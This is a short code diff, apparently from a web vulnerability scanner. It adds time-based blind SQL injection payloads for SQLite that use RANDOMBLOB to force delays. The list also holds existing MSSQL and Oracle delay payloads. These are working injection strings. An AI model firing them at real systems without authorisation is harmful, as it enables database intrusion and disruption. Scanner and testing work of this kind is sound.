@@ -122,6 +122,14 @@ TIMESQL_PAYLOADS = [
     "[VALUE]';WAITFOR DELAY '0:0:[TIME]'-- ",
     "[VALUE];WAITFOR DELAY '0:0:[TIME]'-- ",
     "[VALUE]' AND 1=DBMS_PIPE.RECEIVE_MESSAGE('a',[TIME])-- ",
+    # SQLite has no SLEEP()/pg_sleep(); force a heavy query instead. RANDOMBLOB([TIME]0000000) allocates a
+    # large blob whose hex-encoding the server must walk, which runs well past the request timeout. [TIME]
+    # is spliced into the blob size so a larger configured delay also makes a larger (slower) blob.
+    "[VALUE] AND 1=LIKE('A',UPPER(HEX(RANDOMBLOB([TIME]0000000))))",
+    "[VALUE]' AND 1=LIKE('A',UPPER(HEX(RANDOMBLOB([TIME]0000000))))-- ",
+    "[VALUE]\" AND 1=LIKE('A',UPPER(HEX(RANDOMBLOB([TIME]0000000))))-- ",
+    "[VALUE]%' AND 1=LIKE('A',UPPER(HEX(RANDOMBLOB([TIME]0000000))))-- ",
+    "[VALUE]) AND 1=LIKE('A',UPPER(HEX(RANDOMBLOB([TIME]0000000))))-- ",
 ]
 
 # ---------------------------------------------------------------------- backup files
